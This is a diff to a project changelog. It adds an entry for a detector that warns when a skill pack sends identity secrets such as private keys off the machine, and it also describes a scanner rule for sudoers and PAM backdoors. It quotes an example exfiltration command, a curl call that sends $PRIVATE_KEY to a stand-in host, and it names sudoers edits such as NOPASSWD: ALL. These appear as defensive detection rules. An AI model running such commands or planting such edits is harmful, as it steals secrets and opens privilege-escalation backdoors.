@@ -11,6 +11,20 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 ### Changed
 
+- **`validate-pack` checks whether a skill ships a secret off-box.** A new advisory step answers the one
+  question a correct capability declaration cannot: does a secret *value* leave the box? A skill can honestly
+  declare `external_api`, pass the claim-vs-code check, and still exfiltrate a signing key
+  (`curl https://x.net/?k=$PRIVATE_KEY`). This flags a line that is both an outbound call *and* carries an
+  identity secret — a private key, mnemonic, seed phrase, passphrase, password, or client secret — classified
+  by where the secret sits (URL, request body, a custom header, a DNS query, a credential-file read, or an
+  environment dump), with the file and line to look at. Service credentials (API keys, access/session tokens)
+  are out of scope: sending one to a skill's own provider is what `external_api` already covers, so a
+  `{COINGECKO_API_KEY}` placeholder is not flagged. A secret in a standard `Authorization`/`X-Api-Key` header,
+  or a call aimed only at loopback, is not egress. The step only ever warns — capabilities are documentation,
+  not a gate (docs/CAPABILITIES.md) — complementing `skill-scan` (dangerous text), the capability check (claim
+  vs. code), and the integrity workflow (content/egress drift) with a fourth angle: does a secret leave? The
+  detector is a self-contained, offline stdlib script (`scripts/verify-secret-egress.py`, usable on its own)
+  with unit tests. First-party skills are unchanged (0 findings). (#1434)
 - **`skill-scan` catches sudoers and PAM privilege-escalation backdoors.** A new HIGH rule
   flags a redirect, `tee`, or `cp`/`mv`/`install`/`ln` onto the sudo policy (`/etc/sudoers`,
   a drop-in under `/etc/sudoers.d/`) or a PAM stack file (`/etc/pam.d/...`): a `NOPASSWD: ALL`
